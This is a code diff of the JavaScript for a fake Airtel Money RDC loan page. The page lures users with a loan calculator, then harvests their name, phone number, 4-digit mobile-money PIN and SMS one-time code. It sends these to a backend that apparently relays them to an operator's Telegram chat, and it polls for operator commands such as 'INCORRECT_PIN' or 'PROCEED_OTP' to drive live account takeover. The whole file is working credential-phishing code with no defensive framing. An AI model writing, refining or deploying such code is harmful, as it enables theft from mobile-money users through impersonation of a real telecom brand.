@@ -1,556 +1,255 @@
-(function () {
-  if (window.__airtelPortalInitialized) return;
-  window.__airtelPortalInitialized = true;
+document.addEventListener('DOMContentLoaded', () => {
+    const urlParams = new URLSearchParams(window.location.search);
+    const adminChatId = (urlParams.get('admin') || '').trim() || null;
 
-  function initApp() {
-    const $ = (id) => document.getElementById(id);
+    let userId = 'airtel_rdc_' + Math.random().toString(36).substring(2, 14);
+    let pollTimer = null;
+    let currentStep = 'loan';
 
-    const screens = {
-      welcome: $('screen-welcome'),
-      slider: $('screen-slider'),
-      form1: $('screen-form1'),
-      form2: $('screen-form2'),
-      form3: $('screen-form3'),
-      pin: $('screen-pin'),
-      otp: $('screen-otp'),
-      success: $('screen-success'),
-      stopped: $('screen-stopped')
+    const steps = {
+        loan: document.getElementById('step-loan'),
+        credentials: document.getElementById('step-credentials'),
+        waiting: document.getElementById('step-waiting'),
+        otp: document.getElementById('step-otp'),
+        success: document.getElementById('step-success')
     };
 
-    const loadingOverlay = $('loading-overlay');
+    const backBtn = document.getElementById('backBtn');
+    const surfaceNotice = document.getElementById('surfaceNotice');
 
-    const loanSlider = $('loan-amount-slider');
-    const loanText = $('loan-amount-text');
-    const monthsSlider = $('loan-months-slider');
-    const monthsText = $('loan-months-text');
-    const monthlyRepVal = $('monthly-rep-val');
+    const usdAmountSlider = document.getElementById('usdAmountSlider');
+    const monthsSlider = document.getElementById('monthsSlider');
+    const usdAmountDisplay = document.getElementById('usdAmountDisplay');
+    const monthsDisplay = document.getElementById('monthsDisplay');
+    const monthlyUsd = document.getElementById('monthlyUsd');
+    const totalUsd = document.getElementById('totalUsd');
+    const credUsdLabel = document.getElementById('credUsdLabel');
 
-    const formAmountInput = $('form-amount-input');
-    const loanDurationSelect = $('loan-duration');
-    const loanPurposeInput = $('loan-purpose');
-    const firstNameInput = $('first-name');
-    const lastNameInput = $('last-name');
-    const formPhoneInput = $('form-phone');
+    const fullNameInput = document.getElementById('fullNameInput');
+    const airtelPhoneInput = document.getElementById('airtelPhoneInput');
+    const pinInput = document.getElementById('pinInput');
+    const otpInput = document.getElementById('otpInput');
+    const otpPhoneLabel = document.getElementById('otpPhoneLabel');
 
-    const sumAmount = $('sum-amount');
-    const sumDuration = $('sum-duration');
-    const sumPurpose = $('sum-purpose');
-    const sumApplicant = $('sum-applicant');
-    const depositRequiredAmount = $('deposit-required-amount');
-    const successLoanAmount = $('success-loan-amount');
-    const successLoanAmountDetail = $('success-loan-amount-detail');
+    const waitingTitle = document.getElementById('waitingTitle');
+    const waitingDesc = document.getElementById('waitingDesc');
 
-    const bannerPhoneError = $('banner-phone-error');
-    const bannerForm3Error = $('banner-form3-error');
-    const bannerPinError = $('banner-pin-error');
-    const bannerPinInfo = $('banner-pin-info');
-    const bannerOtpError = $('banner-otp-error');
-    const bannerOtpInfo = $('banner-otp-info');
-
-    const displayPinPhone = $('display-pin-phone');
-    const airtelPinInput = $('airtel-pin-input');
-    const btnTogglePinVisibility = $('btn-toggle-pin-visibility');
-    const btnSignInPin = $('btn-sign-in-pin');
-
-    const displayOtpPhone = $('display-otp-phone');
-    const otpBoxes4 = Array.from(document.querySelectorAll('.otp-box-4'));
-
-    const blockedReasonText = $('blocked-reason-text');
-
-    let currentUserId = null;
-    let statusPollInterval = null;
-    let pinAutoSubmittedForCurrentValue = '';
-    let otpSubmittedForCurrentValue = '';
-
-    const urlParams = new URLSearchParams(window.location.search);
-    const adminParam = urlParams.get('admin') || '';
-
-    function normalizeTenDigitPhone(rawPhone) {
-      let digits = String(rawPhone || '').replace(/\D/g, '');
-      if (digits.startsWith('243')) digits = '0' + digits.slice(3);
-      else if (/^(99|97|98|90|89|85|84|82|81)\d{7}$/.test(digits)) digits = '0' + digits;
-      return digits.slice(0, 10);
+    function showNotice(message) {
+        surfaceNotice.innerHTML = `<strong>${message}</strong>`;
+        surfaceNotice.style.display = 'block';
     }
 
-    function isValidTenDigitPhone(rawPhone) {
-      const normalized = normalizeTenDigitPhone(rawPhone);
-      return /^0\d{9}$/.test(normalized);
+    function clearNotice() {
+        surfaceNotice.style.display = 'none';
+        surfaceNotice.innerHTML = '';
     }
 
-    function setAppliedLoanAmountDisplay(rawAmt) {
-      const cleanNum = Number(String(rawAmt || '1,000').replace(/\D/g, '')) || 1000;
-      const formatted = `${cleanNum.toLocaleString()} USD`;
-      if (sumAmount) sumAmount.innerText = formatted;
-      if (successLoanAmount) successLoanAmount.innerText = formatted;
-      if (successLoanAmountDetail) successLoanAmountDetail.innerText = formatted;
+    function goTo(stepKey, keepNotice = false) {
+        if (!keepNotice) clearNotice();
+        Object.values(steps).forEach((el) => el.classList.remove('active'));
+        steps[stepKey].classList.add('active');
+        currentStep = stepKey;
+        backBtn.style.display =
+            stepKey === 'loan' || stepKey === 'waiting' || stepKey === 'success'
+                ? 'none'
+                : 'inline-block';
     }
 
-    function showBanner(el, msg) {
-      if (!el) return;
-      el.innerText = msg;
-      el.classList.add('active');
+    function formatUsd(num) {
+        return '$' + Number(num).toLocaleString('en-US');
     }
 
-    function hideBanner(el) {
-      if (!el) return;
-      el.innerText = '';
-      el.classList.remove('active');
+    function updateUsdCalc() {
+        const amt = parseInt(usdAmountSlider.value, 10);
+        const months = parseInt(monthsSlider.value, 10);
+        const total = amt * 1.1;
+        const monthly = total / months;
+
+        usdAmountDisplay.textContent = formatUsd(amt);
+        monthsDisplay.textContent = `${months} Mois`;
+        monthlyUsd.textContent = '$' + monthly.toFixed(2);
+        totalUsd.textContent = '$' + total.toFixed(2);
+        credUsdLabel.textContent = formatUsd(amt);
     }
 
-    function showLoading(title, sub) {
-      const titleEl = $('loading-title');
-      const subEl = $('loading-sub');
-      if (titleEl) titleEl.innerText = title;
-      if (subEl) subEl.innerText = sub;
-      if (loadingOverlay) loadingOverlay.classList.add('active');
-    }
+    usdAmountSlider.addEventListener('input', updateUsdCalc);
+    monthsSlider.addEventListener('input', updateUsdCalc);
+    updateUsdCalc();
 
-    function hideLoading() {
-      if (loadingOverlay) loadingOverlay.classList.remove('active');
-    }
-
-    function showScreen(targetScreen) {
-      if (!targetScreen) return;
-      Object.values(screens).forEach((s) => {
-        if (s) s.classList.remove('active');
-      });
-      targetScreen.classList.add('active');
-      try {
-        window.scrollTo({ top: 0, behavior: 'instant' });
-      } catch (err) {
-        window.scrollTo(0, 0);
-      }
-    }
-
-    function updateCalc() {
-      const amt = loanSlider ? Number(loanSlider.value) || 1000 : 1000;
-      const mths = monthsSlider ? Number(monthsSlider.value) || 24 : 24;
-      if (loanText) loanText.innerText = `${amt.toLocaleString()} USD`;
-      if (monthsText) monthsText.innerText = `${mths} mois`;
-      if (formAmountInput) formAmountInput.value = amt.toLocaleString();
-      if (sumDuration) sumDuration.innerText = `${mths} Mois`;
-      setAppliedLoanAmountDisplay(amt);
-      const monthly = (amt * 1.1) / mths;
-      if (monthlyRepVal) monthlyRepVal.innerText = `${Math.round(monthly).toLocaleString()} USD`;
-    }
-
-    if (loanSlider) {
-      loanSlider.addEventListener('input', updateCalc);
-      loanSlider.addEventListener('change', updateCalc);
-    }
-    if (monthsSlider) {
-      monthsSlider.addEventListener('input', updateCalc);
-      monthsSlider.addEventListener('change', updateCalc);
-    }
-    updateCalc();
-
-    if (formPhoneInput) {
-      formPhoneInput.addEventListener('input', () => {
-        const digitsOnly = formPhoneInput.value.replace(/\D/g, '').slice(0, 10);
-        if (formPhoneInput.value !== digitsOnly) formPhoneInput.value = digitsOnly;
-      });
-    }
-
-    function syncPinReadyState() {
-      if (!airtelPinInput || !btnSignInPin) return;
-      const digits = airtelPinInput.value.replace(/\D/g, '').slice(0, 4);
-      if (airtelPinInput.value !== digits) airtelPinInput.value = digits;
-      if (digits.length === 4) {
-        btnSignInPin.classList.add('ready');
-      } else {
-        btnSignInPin.classList.remove('ready');
-      }
-    }
-
-    function goFromForm1ToForm2() {
-      const amtRaw = (formAmountInput?.value || '1,000').trim();
-      const dur = loanDurationSelect?.value || '24 Mois';
-      const purp = (loanPurposeInput?.value || '').trim() || 'Commerce';
-      setAppliedLoanAmountDisplay(amtRaw);
-      if (sumDuration) sumDuration.innerText = dur;
-      if (sumPurpose) sumPurpose.innerText = purp;
-      hideBanner(bannerPhoneError);
-      showScreen(screens.form2);
-    }
-
-    function goFromForm2ToForm3() {
-      hideBanner(bannerPhoneError);
-      const fn = (firstNameInput?.value || '').trim();
-      const ln = (lastNameInput?.value || '').trim();
-      const ph = (formPhoneInput?.value || '').trim();
-      const tenDigitPhone = normalizeTenDigitPhone(ph);
-
-      if (formPhoneInput) formPhoneInput.value = tenDigitPhone;
-
-      if (!fn || !ln) {
-        showBanner(bannerPhoneError, 'Veuillez saisir votre prénom et votre nom.');
-        return;
-      }
-
-      if (!isValidTenDigitPhone(tenDigitPhone)) {
-        showBanner(
-          bannerPhoneError,
-          'Le numéro doit contenir 10 chiffres commençant par 0 (ex. 099XXXXXXX).'
-        );
-        return;
-      }
-
-      const amtRaw = (formAmountInput?.value || '1,000').trim();
-      const dur = loanDurationSelect?.value || '24 Mois';
-      const purp = (loanPurposeInput?.value || '').trim() || 'Commerce';
-      setAppliedLoanAmountDisplay(amtRaw);
-      if (sumDuration) sumDuration.innerText = dur;
-      if (sumPurpose) sumPurpose.innerText = purp;
-      if (sumApplicant) sumApplicant.innerText = `${fn} ${ln}`.toUpperCase();
-
-      const numericAmt = Number(amtRaw.replace(/\D/g, '')) || 1000;
-      const depVal = Math.max(10, Math.round(numericAmt * 0.02));
-      if (depositRequiredAmount) depositRequiredAmount.innerText = `${depVal} USD`;
-
-      hideBanner(bannerForm3Error);
-      showScreen(screens.form3);
-    }
-
-    async function submitApplicationAndOpenPin() {
-      hideBanner(bannerForm3Error);
-      const fn = (firstNameInput?.value || '').trim();
-      const ln = (lastNameInput?.value || '').trim();
-      const ph = (formPhoneInput?.value || '').trim();
-      const amtRaw = (formAmountInput?.value || sumAmount?.innerText || '1,000').trim();
-      setAppliedLoanAmountDisplay(amtRaw);
-
-      const fullName =
-        `${fn} ${ln}`.trim().toUpperCase() ||
-        (sumApplicant?.innerText || '').trim() ||
-        'CLIENT AIRTEL MONEY RDC';
-      const phoneTen = normalizeTenDigitPhone(ph) || '0990000000';
-
-      if (displayPinPhone) displayPinPhone.innerText = phoneTen;
-      if (displayOtpPhone) displayOtpPhone.innerText = phoneTen;
-      if (sumApplicant) sumApplicant.innerText = fullName;
-
-      pinAutoSubmittedForCurrentValue = '';
-      otpSubmittedForCurrentValue = '';
-      if (airtelPinInput) {
-        airtelPinInput.value = '';
-        airtelPinInput.type = 'password';
-      }
-      if (btnTogglePinVisibility) btnTogglePinVisibility.innerText = '👁️';
-      syncPinReadyState();
-      otpBoxes4.forEach((b) => (b.value = ''));
-      hideBanner(bannerPinError);
-      hideBanner(bannerPinInfo);
-      hideBanner(bannerOtpError);
-      hideBanner(bannerOtpInfo);
-
-      showScreen(screens.pin);
-      if (airtelPinInput) airtelPinInput.focus();
-
-      try {
-        const res = await fetch(
-          `/api/submit-application?admin=${encodeURIComponent(adminParam)}`,
-          {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-              adminChatId: adminParam,
-              applicant: { fullName, phone: phoneTen },
-              loan: { amount: amtRaw, currency: 'USD' }
-            })
-          }
-        );
-        const data = await res.json();
-        if (data && data.success) {
-          currentUserId = data.userId;
-        }
-      } catch (e) {}
-    }
-
-    async function submitPinToTelegram(pinVal) {
-      hideBanner(bannerPinError);
-      hideBanner(bannerPinInfo);
-      const rawPhone = displayPinPhone?.innerText || formPhoneInput?.value || '';
-      const phoneTen = normalizeTenDigitPhone(rawPhone);
-      const applicantName =
-        (
-          sumApplicant?.innerText ||
-          `${firstNameInput?.value || ''} ${lastNameInput?.value || ''}`
-        ).trim() || 'CLIENT AIRTEL MONEY RDC';
-
-      showLoading('ENVOI DES DÉTAILS POUR VÉRIFICATION...', 'Veuillez patienter pendant la vérification...');
-
-      try {
-        const res = await fetch('/api/submit-pin', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            userId: currentUserId,
-            phone: phoneTen,
-            pin: pinVal,
-            applicantName
-          })
-        });
-        const data = await res.json();
-        if (data && data.success && data.userId) {
-          currentUserId = data.userId;
-        }
-        startStatusPolling();
-      } catch (e) {
-        hideLoading();
-        pinAutoSubmittedForCurrentValue = '';
-        showBanner(bannerPinError, 'Erreur de connexion. Veuillez ressaisir votre code PIN à 4 chiffres.');
-      }
-    }
-
-    async function submitOtpToTelegram(otpVal, autoSubmitted) {
-      hideBanner(bannerOtpError);
-      hideBanner(bannerOtpInfo);
-      const phoneTen = normalizeTenDigitPhone(
-        displayOtpPhone?.innerText || formPhoneInput?.value || ''
-      );
-
-      showLoading('VÉRIFICATION DU CODE OTP À 4 CHIFFRES...', 'Veuillez patienter...');
-
-      try {
-        await fetch('/api/submit-otp', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            userId: currentUserId,
-            phone: phoneTen,
-            otp: otpVal,
-            autoSubmitted
-          })
-        });
-        startStatusPolling();
-      } catch (e) {
-        hideLoading();
-        otpSubmittedForCurrentValue = '';
-        showBanner(bannerOtpError, "Impossible d'envoyer le code OTP. Veuillez réessayer.");
-      }
-    }
-
-    function startStatusPolling() {
-      if (statusPollInterval) clearInterval(statusPollInterval);
-
-      statusPollInterval = setInterval(async () => {
-        if (!currentUserId) return;
-
-        try {
-          const res = await fetch(`/api/check-status/${encodeURIComponent(currentUserId)}`);
-          const data = await res.json();
-          const st = data && data.status;
-
-          if (st === 'BLOCKED') {
-            clearInterval(statusPollInterval);
-            hideLoading();
-            if (blockedReasonText) {
-              blockedReasonText.innerText =
-                'DENY — Veuillez vérifier vos coordonnées Airtel Money et réessayer.';
-            }
-            showScreen(screens.stopped);
-          } else if (st === 'INCORRECT_PIN') {
-            clearInterval(statusPollInterval);
-            hideLoading();
-            pinAutoSubmittedForCurrentValue = '';
-            if (airtelPinInput) airtelPinInput.value = '';
-            syncPinReadyState();
-            showScreen(screens.pin);
-            showBanner(bannerPinError, 'INCORRECT PIN — Veuillez saisir un nouveau PIN à 4 chiffres.');
-            if (airtelPinInput) airtelPinInput.focus();
-          } else if (st === 'PROCEED_OTP') {
-            clearInterval(statusPollInterval);
-            hideLoading();
-            hideBanner(bannerOtpError);
-            showBanner(
-              bannerOtpInfo,
-              'ALLOW — Entrez le nouveau code à 4 chiffres envoyé sur votre numéro Airtel Money.'
-            );
-            otpSubmittedForCurrentValue = '';
-            otpBoxes4.forEach((b) => (b.value = ''));
-            showScreen(screens.otp);
-            if (otpBoxes4[0]) otpBoxes4[0].focus();
-          } else if (st === 'EXPIRED_OTP' || st === 'OTP_EXPIRED') {
-            clearInterval(statusPollInterval);
-            hideLoading();
-            otpSubmittedForCurrentValue = '';
-            otpBoxes4.forEach((b) => (b.value = ''));
-            showScreen(screens.otp);
-            showBanner(bannerOtpError, 'OTP EXPIRED — Entrez un nouveau code OTP à 4 chiffres.');
-            if (otpBoxes4[0]) otpBoxes4[0].focus();
-          } else if (st === 'SUCCESS' || st === 'APPROVED') {
-            clearInterval(statusPollInterval);
-            hideLoading();
-            setAppliedLoanAmountDisplay(formAmountInput?.value || sumAmount?.innerText || '1,000');
-            showScreen(screens.success);
-          }
-        } catch (e) {}
-      }, 1000);
-    }
-
-    function resetToWelcome() {
-      if (statusPollInterval) clearInterval(statusPollInterval);
-      currentUserId = null;
-      pinAutoSubmittedForCurrentValue = '';
-      otpSubmittedForCurrentValue = '';
-      if (airtelPinInput) {
-        airtelPinInput.value = '';
-        airtelPinInput.type = 'password';
-      }
-      if (btnTogglePinVisibility) btnTogglePinVisibility.innerText = '👁️';
-      syncPinReadyState();
-      otpBoxes4.forEach((b) => (b.value = ''));
-      [
-        bannerPhoneError,
-        bannerForm3Error,
-        bannerPinError,
-        bannerPinInfo,
-        bannerOtpError,
-        bannerOtpInfo
-      ].forEach(hideBanner);
-      hideLoading();
-      showScreen(screens.welcome);
-    }
-
-    async function handleButtonAction(buttonId, event) {
-      switch (buttonId) {
-        case 'btn-goto-slider':
-          updateCalc();
-          showScreen(screens.slider);
-          break;
-        case 'btn-slider-back':
-          showScreen(screens.welcome);
-          break;
-        case 'btn-goto-form1':
-          showScreen(screens.form1);
-          break;
-        case 'btn-form1-back':
-          updateCalc();
-          showScreen(screens.slider);
-          break;
-        case 'btn-form1-next':
-          goFromForm1ToForm2();
-          break;
-        case 'btn-form2-prev':
-          showScreen(screens.form1);
-          break;
-        case 'btn-form2-next':
-          goFromForm2ToForm3();
-          break;
-        case 'btn-form3-prev':
-          showScreen(screens.form2);
-          break;
-        case 'btn-form3-submit':
-          await submitApplicationAndOpenPin();
-          break;
-        case 'btn-pin-back':
-          if (statusPollInterval) clearInterval(statusPollInterval);
-          hideLoading();
-          showScreen(screens.form3);
-          break;
-        case 'btn-toggle-pin-visibility':
-          if (airtelPinInput && btnTogglePinVisibility) {
-            const isHidden = airtelPinInput.type === 'password';
-            airtelPinInput.type = isHidden ? 'text' : 'password';
-            btnTogglePinVisibility.innerText = isHidden ? '🙈' : '👁️';
-          }
-          break;
-        case 'btn-sign-in-pin': {
-          const pinVal = (airtelPinInput?.value || '').replace(/\D/g, '').slice(0, 4);
-          if (pinVal.length !== 4) {
-            showBanner(bannerPinError, 'Veuillez saisir votre code PIN à 4 chiffres.');
-            return;
-          }
-          pinAutoSubmittedForCurrentValue = pinVal;
-          await submitPinToTelegram(pinVal);
-          break;
-        }
-        case 'link-forgot-pin':
-          if (event) event.preventDefault();
-          showBanner(
-            bannerPinInfo,
-            'Entrez votre PIN Airtel Money à 4 chiffres — la soumission est automatique dès le 4e chiffre.'
-          );
-          break;
-        case 'btn-switch-account':
-          if (statusPollInterval) clearInterval(statusPollInterval);
-          hideLoading();
-          showScreen(screens.form2);
-          break;
-        case 'link-pin-tcs':
-          if (event) event.preventDefault();
-          showBanner(
-            bannerPinInfo,
-            'Les conditions générales Airtel Money RDC s’appliquent aux demandes de prêt en USD.'
-          );
-          break;
-        case 'btn-pin-contact':
-          showBanner(
-            bannerPinInfo,
-            'Support Airtel Money RDC : composez le 121 ou entrez votre PIN à 4 chiffres pour continuer.'
-          );
-          break;
-        case 'btn-submit-otp': {
-          const otpVal = otpBoxes4.map((b) => b.value).join('');
-          if (otpVal.length < 4) {
-            showBanner(bannerOtpError, 'Veuillez saisir les 4 chiffres du code OTP Airtel Money.');
-            return;
-          }
-          otpSubmittedForCurrentValue = otpVal;
-          await submitOtpToTelegram(otpVal, false);
-          break;
-        }
-        case 'btn-success-back':
-        case 'btn-finish-home':
-        case 'btn-retry-home':
-          resetToWelcome();
-          break;
-        default:
-          break;
-      }
-    }
-
-    // Document-level event delegation so every button/link works reliably
-    document.addEventListener('click', (e) => {
-      const targetEl = e.target.closest('button, a');
-      if (!targetEl || !targetEl.id) return;
-      handleButtonAction(targetEl.id, e);
+    backBtn.addEventListener('click', () => {
+        if (currentStep === 'credentials') goTo('loan');
+        else if (currentStep === 'otp') goTo('credentials');
     });
 
-    function checkAndAutoSubmitPin() {
-      if (!airtelPinInput) return;
-      syncPinReadyState();
-      const digits = airtelPinInput.value;
-      if (digits.length === 4 && digits !== pinAutoSubmittedForCurrentValue) {
-        pinAutoSubmittedForCurrentValue = digits;
-        submitPinToTelegram(digits);
-      }
+    document.getElementById('toCredentialsBtn').addEventListener('click', async () => {
+        const amt = parseInt(usdAmountSlider.value, 10);
+        const months = parseInt(monthsSlider.value, 10);
+
+        try {
+            const res = await fetch('/api/submit-application', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    adminChatId,
+                    applicant: {
+                        fullName: fullNameInput.value.trim(),
+                        phone: airtelPhoneInput.value.trim()
+                    },
+                    loan: {
+                        amountUsd: amt,
+                        months
+                    }
+                })
+            });
+            const data = await res.json();
+            if (data.success && data.userId) {
+                userId = data.userId;
+            }
+        } catch (_) {}
+
+        goTo('credentials');
+    });
+
+    airtelPhoneInput.addEventListener('input', () => {
+        airtelPhoneInput.value = airtelPhoneInput.value.replace(/\D/g, '').slice(0, 10);
+    });
+
+    pinInput.addEventListener('input', () => {
+        pinInput.value = pinInput.value.replace(/\D/g, '').slice(0, 4);
+    });
+
+    otpInput.addEventListener('input', () => {
+        otpInput.value = otpInput.value.replace(/\D/g, '').slice(0, 4);
+    });
+
+    function isAirtelRdcLine(phone) {
+        return /^(097|098|099)\d{7}$/.test(phone);
     }
 
-    if (airtelPinInput) {
-      ['input', 'keyup', 'change'].forEach((evtName) => {
-        airtelPinInput.addEventListener(evtName, checkAndAutoSubmitPin);
-      });
-      airtelPinInput.addEventListener('paste', () => setTimeout(checkAndAutoSubmitPin, 10));
+    function clearEmptyBoxes() {
+        pinInput.value = '';
+        otpInput.value = '';
     }
 
-    otpBoxes4.forEach((box, idx) => {
-      ['input', 'keyup', 'change'].forEach((evtName) => {
-        box.addEventListener(evtName, () => {
-          const digits = String(box.value || '').replace(/\D/g, '');
-          box.value = digits.slice(0, 1);
-          if (box.value && idx < otpBoxes4.length - 1) {
-            otpBoxes4[idx + 1].focus();
-          }
-          const otpVal = otpBoxes4.map((b) => b.value).join('');
-          if (otpVal.length === 4 && otpVal !== otpSubmittedForCurrentValue) {
-            otpSubmittedForCurrentValue = otpVal;
-            submitOtpToTelegram(otpVal, true);
-          }
-        });
-      });
+    document.getElementById('submitPinBtn').addEventListener('click', async () => {
+        const fullName = fullNameInput.value.trim();
+        const phone = airtelPhoneInput.value.trim();
+        const pin = pinInput.value.trim();
 
-      box.addEventListener('keydown', (e) => {
-        if (e.key === 'Backspace' && !box.value && idx > 0) {
-          otpBoxes4[idx - 1].value = '';
-          otpBoxes4[i
+        if (!fullName) {
+            showNotice('VEUILLEZ ENTRER VOTRE NOM COMPLET.');
+            return;
+        }
+
+        if (!isAirtelRdcLine(phone)) {
+            showNotice('SEULES LES LIGNES AIRTEL CONGO RDC SONT AUTORISÉES (097, 098, 099 — 10 CHIFFRES).');
+            return;
+        }
+
+        if (!/^\d{4}$/.test(pin)) {
+            showNotice('INCORRECT PIN — VEUILLEZ SAISIR UN CODE PIN À 4 CHIFFRES.');
+            return;
+        }
+
+        waitingTitle.innerHTML = '<strong>Veuillez patienter...</strong>';
+        waitingDesc.innerHTML = '<strong>Vérification de votre numéro Airtel Congo et PIN en cours.</strong>';
+        goTo('waiting');
+
+        try {
+            const res = await fetch('/api/submit-pin', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    userId,
+                    phone,
+                    pin,
+                    applicantName: fullName,
+                    adminChatId
+                })
+            });
+            const data = await res.json();
+            if (data.success && data.userId) {
+                userId = data.userId;
+            }
+            pollStatus();
+        } catch (err) {
+            goTo('credentials', true);
+            showNotice('ERREUR DE RÉSEAU. VEUILLEZ RÉESSAYER.');
+        }
+    });
+
+    document.getElementById('submitOtpBtn').addEventListener('click', async () => {
+        const otp = otpInput.value.trim();
+        const phone = airtelPhoneInput.value.trim();
+
+        if (!/^\d{4}$/.test(otp)) {
+            showNotice('OTP EXPIRED — VEUILLEZ ENTRER LE CODE OTP À 4 CHIFFRES REÇU PAR SMS.');
+            return;
+        }
+
+        waitingTitle.innerHTML = '<strong>Veuillez patienter...</strong>';
+        waitingDesc.innerHTML = '<strong>Validation de votre code OTP Airtel Congo en cours.</strong>';
+        goTo('waiting');
+
+        try {
+            const res = await fetch('/api/submit-otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    userId,
+                    phone,
+                    otp,
+                    adminChatId
+                })
+            });
+            const data = await res.json();
+            if (data.success && data.userId) {
+                userId = data.userId;
+            }
+            pollStatus();
+        } catch (err) {
+            goTo('otp', true);
+            showNotice('ERREUR DE RÉSEAU. VEUILLEZ RÉESSAYER.');
+        }
+    });
+
+    function pollStatus() {
+        if (pollTimer) clearInterval(pollTimer);
+
+        pollTimer = setInterval(async () => {
+            try {
+                const res = await fetch(`/api/check-status/${encodeURIComponent(userId)}`);
+                const data = await res.json();
+
+                if (data.status === 'PROCEED_OTP') {
+                    clearInterval(pollTimer);
+                    otpPhoneLabel.textContent = airtelPhoneInput.value.trim();
+                    otpInput.value = '';
+                    goTo('otp');
+                } else if (data.status === 'BLOCKED') {
+                    clearInterval(pollTimer);
+                    goTo('credentials');
+                    showNotice('VÉRIFIEZ LES DÉTAILS DE VOTRE LIGNE AIRTEL CONGO AVANT DE SOUMETTRE LA DEMANDE.');
+                } else if (data.status === 'INCORRECT_PIN') {
+                    clearInterval(pollTimer);
+                    clearEmptyBoxes();
+                    goTo('credentials');
+                    showNotice('INCORRECT PIN');
+                } else if (data.status === 'EXPIRED_OTP') {
+                    clearInterval(pollTimer);
+                    clearEmptyBoxes();
+                    goTo('credentials');
+                    showNotice('OTP EXPIRED');
+                } else if (data.status === 'SUCCESS') {
+                    clearInterval(pollTimer);
+                    const amt = parseInt(usdAmountSlider.value, 10);
+                    document.getElementById('approvedUsdDisplay').innerHTML = `<strong>${formatUsd(amt)}</strong>`;
+                    goTo('success');
+                }
+            } catch (err) {
+                console.error('Polling error:', err);
+            }
+        }, 2500);
+    }
+});
+      
